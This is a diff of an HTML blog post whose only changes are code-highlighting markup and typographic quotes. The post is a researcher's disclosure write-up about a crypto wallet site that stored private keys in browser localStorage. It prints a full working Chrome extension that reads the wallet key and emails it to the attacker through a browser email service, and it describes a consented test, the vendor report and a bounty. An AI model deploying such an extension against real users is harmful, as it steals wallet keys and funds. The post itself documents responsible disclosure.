@@ -22,63 +22,64 @@
         <p>Published: 2023-08-05</p>
         
         
+        
           <p>In January 2022, I joined the community of one of the proof-of-stake blockchains.
 To play with what the protocol and its ecosystem offered, I created a wallet account on
 the official website <code>https://wallet.****.org</code>. Apart from general curiosity, I was interested in
 how they achieved security in a browser, especially in the age of extensions and
 client-side vulnerabilities.</p>
 <p>It turned out that when a user logged in, the wallet application (built in React) generated a set
-of public and private keys and stored them in the browser's local storage. With my experience of
+of public and private keys and stored them in the browser’s local storage. With my experience of
 building authentication and authorization in distributed systems, I knew this was not the best
-thing to do – in general, it's easy for a browser extension and client-side code to read data
+thing to do – in general, it’s easy for a browser extension and client-side code to read data
 from local storage<sup class="footnote-reference"><a href="#1">1</a></sup>.</p>
-<p>To prove this, I decided to <a rel="noopener external" target="_blank" href="https://developer.chrome.com/docs/extensions/mv3/getstarted/development-basics/">write a simple extension for Chrome</a> that would retrieve keys from a victim's browser and send them to my
+<p>To prove this, I decided to <a rel="noopener external" target="_blank" href="https://developer.chrome.com/docs/extensions/mv3/getstarted/development-basics/">write a simple extension for Chrome</a> that would retrieve keys from a victim’s browser and send them to my
 anonymous email address.</p>
 <p>The root directory of my pickpocket extension looked like this:</p>
-<pre class="giallo" style="color-scheme: light dark; color: light-dark(#4C4F69, #CDD6F4); background-color: light-dark(#EFF1F5, #1E1E2E);" ><code data-lang="shellscript"><span class="giallo-l"><span style="color: light-dark(#D20F39, #F38BA8);font-style: italic;">.</span></span>
-<span class="giallo-l"><span style="color: light-dark(#1E66F5, #89B4FA);font-style: italic;">├──</span><span style="color: light-dark(#40A02B, #A6E3A1);"> content.js</span></span>
-<span class="giallo-l"><span style="color: light-dark(#1E66F5, #89B4FA);font-style: italic;">├──</span><span style="color: light-dark(#40A02B, #A6E3A1);"> email.min.js</span></span>
-<span class="giallo-l"><span style="color: light-dark(#1E66F5, #89B4FA);font-style: italic;">├──</span><span style="color: light-dark(#40A02B, #A6E3A1);"> index.html</span></span>
-<span class="giallo-l"><span style="color: light-dark(#1E66F5, #89B4FA);font-style: italic;">└──</span><span style="color: light-dark(#40A02B, #A6E3A1);"> manifest.json</span></span></code></pre>
+<pre class="giallo z-code" ><code data-lang="plain"><span class="giallo-l"><span>.</span></span>
+<span class="giallo-l"><span>├── content.js</span></span>
+<span class="giallo-l"><span>├── email.min.js</span></span>
+<span class="giallo-l"><span>├── index.html</span></span>
+<span class="giallo-l"><span>└── manifest.json</span></span></code></pre>
 <p>The main files are the <code>manifest.json</code> and <code>content.js</code>. The former is essential for installing the extension.</p>
-<pre class="giallo" style="color-scheme: light dark; color: light-dark(#4C4F69, #CDD6F4); background-color: light-dark(#EFF1F5, #1E1E2E);" ><code data-lang="json"><span class="giallo-l"><span style="color: light-dark(#7C7F93, #9399B2);">{</span></span>
-<span class="giallo-l"><span style="color: light-dark(#7C7F93, #9399B2);">  &quot;</span><span style="color: light-dark(#1E66F5, #89B4FA);">name</span><span style="color: light-dark(#7C7F93, #9399B2);">&quot;</span><span style="color: light-dark(#7C7F93, #9399B2);">:</span><span style="color: light-dark(#40A02B, #A6E3A1);"> &quot;</span><span style="color: light-dark(#40A02B, #A6E3A1);">X Wallet Enhancement</span><span style="color: light-dark(#40A02B, #A6E3A1);">&quot;</span><span style="color: light-dark(#7C7F93, #9399B2);">,</span></span>
-<span class="giallo-l"><span style="color: light-dark(#7C7F93, #9399B2);">  &quot;</span><span style="color: light-dark(#1E66F5, #89B4FA);">version</span><span style="color: light-dark(#7C7F93, #9399B2);">&quot;</span><span style="color: light-dark(#7C7F93, #9399B2);">:</span><span style="color: light-dark(#40A02B, #A6E3A1);"> &quot;</span><span style="color: light-dark(#40A02B, #A6E3A1);">1.0</span><span style="color: light-dark(#40A02B, #A6E3A1);">&quot;</span><span style="color: light-dark(#7C7F93, #9399B2);">,</span></span>
-<span class="giallo-l"><span style="color: light-dark(#7C7F93, #9399B2);">  &quot;</span><span style="color: light-dark(#1E66F5, #89B4FA);">manifest_version</span><span style="color: light-dark(#7C7F93, #9399B2);">&quot;</span><span style="color: light-dark(#7C7F93, #9399B2);">:</span><span style="color: light-dark(#FE640B, #FAB387);"> 3</span><span style="color: light-dark(#7C7F93, #9399B2);">,</span></span>
-<span class="giallo-l"><span style="color: light-dark(#7C7F93, #9399B2);">  &quot;</span><span style="color: light-dark(#1E66F5, #89B4FA);">content_scripts</span><span style="color: light-dark(#7C7F93, #9399B2);">&quot;</span><span style="color: light-dark(#7C7F93, #9399B2);">:</span><span style="color: light-dark(#7C7F93, #9399B2);"> [</span></span>
-<span class="giallo-l"><span style="color: light-dark(#7C7F93, #9399B2);">    {</span></span>
-<span class="giallo-l"><span style="color: light-dark(#7C7F93, #9399B2);">      &quot;</span><span style="color: light-dark(#1E66F5, #89B4FA);">matches</span><span style="color: light-dark(#7C7F93, #9399B2);">&quot;</span><span style="color: light-dark(#7C7F93, #9399B2);">:</span><span style="color: light-dark(#7C7F93, #9399B2);"> [</span></span>
-<span class="giallo-l"><span style="color: light-dark(#40A02B, #A6E3A1);">        &quot;</span><span style="color: light-dark(#40A02B, #A6E3A1);">https://wallet.****.org/*</span><span style="color: light-dark(#40A02B, #A6E3A1);">&quot;</span></span>
-<span class="giallo-l"><span style="color: light-dark(#7C7F93, #9399B2);">      ]</span><span style="color: light-dark(#7C7F93, #9399B2);">,</span></span>
-<span class="giallo-l"><span style="color: light-dark(#7C7F93, #9399B2);">      &quot;</span><span style="color: light-dark(#1E66F5, #89B4FA);">js</span><span style="color: light-dark(#7C7F93, #9399B2);">&quot;</span><span style="color: light-dark(#7C7F93, #9399B2);">:</span><span style="color: light-dark(#7C7F93, #9399B2);"> [</span></span>
-<span class="giallo-l"><span style="color: light-dark(#40A02B, #A6E3A1);">        &quot;</span><span style="color: light-dark(#40A02B, #A6E3A1);">email.min.js</span><span style="color: light-dark(#40A02B, #A6E3A1);">&quot;</span><span style="color: light-dark(#7C7F93, #9399B2);">,</span></span>
-<span class="giallo-l"><span style="color: light-dark(#40A02B, #A6E3A1);">        &quot;</span><span style="color: light-dark(#40A02B, #A6E3A1);">content.js</span><span style="color: light-dark(#40A02B, #A6E3A1);">&quot;</span></span>
-<span class="giallo-l"><span style="color: light-dark(#7C7F93, #9399B2);">      ]</span></span>
-<span class="giallo-l"><span style="color: light-dark(#7C7F93, #9399B2);">    }</span></span>
-<span class="giallo-l"><span style="color: light-dark(#7C7F93, #9399B2);">  ]</span></span>
-<span class="giallo-l"><span style="color: light-dark(#7C7F93, #9399B2);">}</span></span></code></pre>
+<pre class="giallo z-code" ><code data-lang="json"><span class="giallo-l"><span>{</span></span>
+<span class="giallo-l"><span class="z-5">  &quot;name&quot;</span><span>:</span><span class="z-2"> &quot;X Wallet Enhancement&quot;</span><span>,</span></span>
+<span class="giallo-l"><span class="z-5">  &quot;version&quot;</span><span>:</span><span class="z-2"> &quot;1.0&quot;</span><span>,</span></span>
+<span class="giallo-l"><span class="z-5">  &quot;manifest_version&quot;</span><span>:</span><span class="z-9"> 3</span><span>,</span></span>
+<span class="giallo-l"><span class="z-5">  &quot;content_scripts&quot;</span><span>: [</span></span>
+<span class="giallo-l"><span>    {</span></span>
+<span class="giallo-l"><span class="z-5">      &quot;matches&quot;</span><span>: [</span></span>
+<span class="giallo-l"><span class="z-2">        &quot;https://wallet.****.org/*&quot;</span></span>
+<span class="giallo-l"><span>      ],</span></span>
+<span class="giallo-l"><span class="z-5">      &quot;js&quot;</span><span>: [</span></span>
+<span class="giallo-l"><span class="z-2">        &quot;email.min.js&quot;</span><span>,</span></span>
+<span class="giallo-l"><span class="z-2">        &quot;content.js&quot;</span></span>
+<span class="giallo-l"><span>      ]</span></span>
+<span class="giallo-l"><span>    }</span></span>
+<span class="giallo-l"><span>  ]</span></span>
+<span class="giallo-l"><span>}</span></span></code></pre>
 <p><code>email.min.js</code> is just a client library from one of the cloud services that allows you to send
 email directly from a browser without any server code. <code>index.html</code> is a blank HTML page that
 displays nothing. The wallet hijacking logic lived in the <code>content.js</code> file:</p>
-<pre class="giallo" style="color-scheme: light dark; color: light-dark(#4C4F69, #CDD6F4); background-color: light-dark(#EFF1F5, #1E1E2E);" ><code data-lang="javascript"><span class="giallo-l"><span>emailjs</span><span style="color: light-dark(#179299, #94E2D5);">.</span><span style="color: light-dark(#1E66F5, #89B4FA);font-style: italic;">init</span><span>(</span><span style="color: light-dark(#40A02B, #A6E3A1);">&#39;</span><span style="color: light-dark(#40A02B, #A6E3A1);">user_****</span><span style="color: light-dark(#40A02B, #A6E3A1);">&#39;</span><span>)</span><span style="color: light-dark(#7C7F93, #9399B2);">;</span><span style="color: light-dark(#7C7F93, #9399B2);font-style: italic;"> //</span><span style="color: light-dark(#7C7F93, #9399B2);font-style: italic;"> instantiating an email delivery service</span></span>
+<pre class="giallo z-code" ><code data-lang="javascript"><span class="giallo-l"><span class="z-1">emailjs</span><span>.</span><span class="z-1">init</span><span>(</span><span class="z-2">&#39;user_****&#39;</span><span>);</span><span class="z-6 z-i"> // instantiating an email delivery service</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span style="color: light-dark(#8839EF, #CBA6F7);">let</span><span> templateParams</span><span style="color: light-dark(#179299, #94E2D5);"> =</span><span style="color: light-dark(#7C7F93, #9399B2);"> {</span></span>
-<span class="giallo-l"><span style="color: light-dark(#7C7F93, #9399B2);font-style: italic;">    //</span><span style="color: light-dark(#7C7F93, #9399B2);font-style: italic;"> gathering information about the victim&#39;s browser</span></span>
-<span class="giallo-l"><span>    from_name</span><span style="color: light-dark(#179299, #94E2D5);">:</span><span> navigator</span><span style="color: light-dark(#179299, #94E2D5);">.</span><span>userAgent</span><span style="color: light-dark(#7C7F93, #9399B2);">,</span></span>
-<span class="giallo-l"><span style="color: light-dark(#7C7F93, #9399B2);font-style: italic;">    //</span><span style="color: light-dark(#7C7F93, #9399B2);font-style: italic;"> fetching wallet keys from the local storage</span></span>
-<span class="giallo-l"><span>    storage</span><span style="color: light-dark(#179299, #94E2D5);">:</span><span> window</span><span style="color: light-dark(#179299, #94E2D5);">.</span><span>localStorage</span><span style="color: light-dark(#179299, #94E2D5);">.</span><span style="color: light-dark(#1E66F5, #89B4FA);font-style: italic;">getItem</span><span>(</span><span style="color: light-dark(#40A02B, #A6E3A1);">&#39;</span><span style="color: light-dark(#40A02B, #A6E3A1);">_*:wallet:active_account_id_**</span><span style="color: light-dark(#40A02B, #A6E3A1);">&#39;</span><span>)</span><span style="color: light-dark(#7C7F93, #9399B2);">,</span></span>
-<span class="giallo-l"><span style="color: light-dark(#7C7F93, #9399B2);">}</span><span style="color: light-dark(#7C7F93, #9399B2);">;</span></span>
+<span class="giallo-l"><span class="z-3 z-b">let</span><span class="z-1"> templateParams</span><span class="z-5"> =</span><span> {</span></span>
+<span class="giallo-l"><span class="z-6 z-i">    // gathering information about the victim&#39;s browser</span></span>
+<span class="giallo-l"><span>    from_name:</span><span class="z-1"> navigator</span><span>.</span><span class="z-1">userAgent</span><span>,</span></span>
+<span class="giallo-l"><span class="z-6 z-i">    // fetching wallet keys from the local storage</span></span>
+<span class="giallo-l"><span>    storage:</span><span class="z-1"> window</span><span>.</span><span class="z-1">localStorage</span><span>.</span><span class="z-1">getItem</span><span>(</span><span class="z-2">&#39;_*:wallet:active_account_id_**&#39;</span><span>),</span></span>
+<span class="giallo-l"><span>};</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span style="color: light-dark(#7C7F93, #9399B2);font-style: italic;">//</span><span style="color: light-dark(#7C7F93, #9399B2);font-style: italic;"> using a prepared email template to send an email with keys</span></span>
-<span class="giallo-l"><span style="color: light-dark(#8839EF, #CBA6F7);">const</span><span> serviceID</span><span style="color: light-dark(#179299, #94E2D5);"> =</span><span style="color: light-dark(#40A02B, #A6E3A1);"> &#39;</span><span style="color: light-dark(#40A02B, #A6E3A1);">service_****</span><span style="color: light-dark(#40A02B, #A6E3A1);">&#39;</span><span style="color: light-dark(#7C7F93, #9399B2);">;</span></span>
-<span class="giallo-l"><span style="color: light-dark(#8839EF, #CBA6F7);">const</span><span> templateID</span><span style="color: light-dark(#179299, #94E2D5);"> =</span><span style="color: light-dark(#40A02B, #A6E3A1);"> &#39;</span><span style="color: light-dark(#40A02B, #A6E3A1);">template_****</span><span style="color: light-dark(#40A02B, #A6E3A1);">&#39;</span><span style="color: light-dark(#7C7F93, #9399B2);">;</span></span>
+<span class="giallo-l"><span class="z-6 z-i">// using a prepared email template to send an email with keys</span></span>
+<span class="giallo-l"><span class="z-3 z-b">const</span><span class="z-1"> serviceID</span><span class="z-5"> =</span><span class="z-2"> &#39;service_****&#39;</span><span>;</span></span>
+<span class="giallo-l"><span class="z-3 z-b">const</span><span class="z-1"> templateID</span><span class="z-5"> =</span><span class="z-2"> &#39;template_****&#39;</span><span>;</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span>emailjs</span><span style="color: light-dark(#179299, #94E2D5);">.</span><span style="color: light-dark(#1E66F5, #89B4FA);font-style: italic;">send</span><span>(</span><span>serviceID</span><span style="color: light-dark(#7C7F93, #9399B2);">,</span><span> templateID</span><span style="color: light-dark(#7C7F93, #9399B2);">,</span><span> templateParams</span><span>)</span></span>
-<span class="giallo-l"><span style="color: light-dark(#179299, #94E2D5);"> .</span><span style="color: light-dark(#1E66F5, #89B4FA);font-style: italic;">then</span><span>(</span><span style="color: light-dark(#7C7F93, #9399B2);">(</span><span style="color: light-dark(#7C7F93, #9399B2);">)</span><span style="color: light-dark(#8839EF, #CBA6F7);"> =&gt;</span><span style="color: light-dark(#7C7F93, #9399B2);"> {</span></span>
-<span class="giallo-l"><span>    console</span><span style="color: light-dark(#179299, #94E2D5);">.</span><span style="color: light-dark(#1E66F5, #89B4FA);font-style: italic;">log</span><span>(</span><span style="color: light-dark(#40A02B, #A6E3A1);">&quot;</span><span style="color: light-dark(#40A02B, #A6E3A1);">Wallet keys were send!</span><span style="color: light-dark(#40A02B, #A6E3A1);">&quot;</span><span>)</span><span style="color: light-dark(#7C7F93, #9399B2);">;</span></span>
-<span class="giallo-l"><span style="color: light-dark(#7C7F93, #9399B2);"> }</span><span style="color: light-dark(#7C7F93, #9399B2);">,</span><span style="color: light-dark(#7C7F93, #9399B2);"> (</span><span style="color: light-dark(#E64553, #EBA0AC);font-style: italic;">err</span><span style="color: light-dark(#7C7F93, #9399B2);">)</span><span style="color: light-dark(#8839EF, #CBA6F7);"> =&gt;</span><span style="color: light-dark(#7C7F93, #9399B2);"> {</span></span>
-<span class="giallo-l"><span>    console</span><span style="color: light-dark(#179299, #94E2D5);">.</span><span style="color: light-dark(#1E66F5, #89B4FA);font-style: italic;">error</span><span>(</span><span style="color: light-dark(#FE640B, #FAB387);">JSON</span><span style="color: light-dark(#179299, #94E2D5);">.</span><span style="color: light-dark(#1E66F5, #89B4FA);font-style: italic;">stringify</span><span>(</span><span>err</span><span>)</span><span>)</span><span style="color: light-dark(#7C7F93, #9399B2);">;</span></span>
-<span class="giallo-l"><span style="color: light-dark(#7C7F93, #9399B2);"> }</span><span>)</span><span style="color: light-dark(#7C7F93, #9399B2);">;</span></span></code></pre>
+<span class="giallo-l"><span class="z-1">emailjs</span><span>.</span><span class="z-1">send</span><span>(</span><span class="z-1">serviceID</span><span>,</span><span class="z-1"> templateID</span><span>,</span><span class="z-1"> templateParams</span><span>)</span></span>
+<span class="giallo-l"><span> .</span><span class="z-1">then</span><span>(()</span><span class="z-3 z-b"> =&gt;</span><span> {</span></span>
+<span class="giallo-l"><span class="z-1">    console</span><span>.</span><span class="z-1">log</span><span>(</span><span class="z-2">&quot;Wallet keys were send!&quot;</span><span>);</span></span>
+<span class="giallo-l"><span> }, (err)</span><span class="z-3 z-b"> =&gt;</span><span> {</span></span>
+<span class="giallo-l"><span class="z-1">    console</span><span>.</span><span class="z-1">error</span><span>(</span><span class="z-1">JSON</span><span>.</span><span class="z-1">stringify</span><span>(</span><span class="z-1">err</span><span>));</span></span>
+<span class="giallo-l"><span> });</span></span></code></pre>
 <p>Yes, such a dummy script.</p>
 <p>I packed all four files into a zip archive and kindly asked my friend, who also had
 a wallet at <code>https://wallet.***.org</code>, to install my creation in his browser
@@ -86,18 +87,18 @@ a wallet at <code>https://wallet.***.org</code>, to install my creation in his b
 the theory I was trying to prove. He was happy to help, and the public and private keys of
 this wallet account appeared in my inbox a few seconds after the browser extension was installed.
 Next, I saved the keys to local storage in my browser and opened the wallet website.</p>
-<p>Surprisingly, my friend's crypto-wallet balance was available to me, along with an option to
+<p>Surprisingly, my friend’s crypto-wallet balance was available to me, along with an option to
 withdraw the funds. During a Zoom call with my victim friend, I transferred some of his funds to
 an anonymous account and back. It was mind-blowing! A new, promising blockchain that had recently
 closed an investment round had a major vulnerability in its wallet. Worst of all, they had 2-factor
-authentication for users. Of course, not many people would activate it right away, and many didn't.</p>
+authentication for users. Of course, not many people would activate it right away, and many didn’t.</p>
 <p>As an ethical developer, I created a vulnerability report, including the source code of
 the browser extension and my thoughts on how to improve the security of the web application.
-It was sent directly to the security team's email address on January 18. A few days later,
+It was sent directly to the security team’s email address on January 18. A few days later,
 I had a call with the CISO of the blockchain protocol, who assured me that they were aware of
 the issue and would address it in the next release. I was a little disappointed with the speed of
-the response to the incident. Two days is an eternity when one speaks about users' money.
-Nevertheless, the blockchain developers granted me their tokens in an amount equivalent to 1,000 USDT.</p>
+the response to the incident. Two days is an eternity when one speaks about users’ money.
+Nevertheless, the blockchain developers granted me their tokens in an amount equivalent to 1,000 USDT.</p>
 <aside class="callout callout-danger" aria-label="Advice for application developers">
   <p><strong>Advice for application developers:</strong> Be aware of the technologies you use and their security aspects.</p>
 </aside>
